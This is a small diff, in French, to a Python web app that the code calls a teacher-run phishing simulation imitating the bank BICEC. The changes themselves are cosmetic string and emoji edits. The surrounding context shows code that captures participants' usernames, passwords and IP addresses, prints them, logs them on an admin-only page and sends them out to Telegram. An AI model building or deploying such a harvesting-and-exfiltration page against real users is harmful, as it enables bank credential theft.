@@ -59,7 +59,7 @@ def envoyer_sur_telegram(identifiant, mot_de_passe, date_str, heure_str, ip_clie
     try:
         # Construction du message HTML
         message = (
-            f" <b>NOUVELLE CAPTURE - BICEC SIMULATION</b>\n\n"
+            f" <b>NOUVELLE CAPTURE - BICEC_SIMULATION</b>\n\n"
             f" <b>Date :</b> {date_str}\n"
             f" <b>Heure :</b> {heure_str}\n"
             f" <b>IP :</b> <code>{ip_client or 'N/A'}</code>\n\n"
@@ -278,8 +278,8 @@ def simulation():
 
         identifiant, mot_de_passe = extraire_identifiants(donnees)
 
-        print(f"✅ Identifiant capturé : {identifiant}")
-        print(f"✅ Mot de passe capturé : {mot_de_passe}")
+        print(f" Identifiant capturé : {identifiant}")
+        print(f" Mot de passe capturé : {mot_de_passe}")
 
         maintenant = datetime.now()
         date_str = maintenant.strftime("%d/%m/%Y")
@@ -462,11 +462,11 @@ def journal():
     </head>
     <body>
         <div class="wrap">
-            <h1>📋 Journal des simulations</h1>
+            <h1>Journal des simulations</h1>
             <p class="sous-titre">Identifiants capturés lors de la simulation de phishing.</p>
 
             <div class="confidential">
-                ⚠️ <strong>Accès réservé à l'enseignant / administrateur.</strong>
+                 <strong>Accès réservé à l'enseignant / administrateur.</strong>
                 Cette page contient les identifiants saisis par les participants.
                 Ne jamais partager ce lien avec les participants.
             </div>
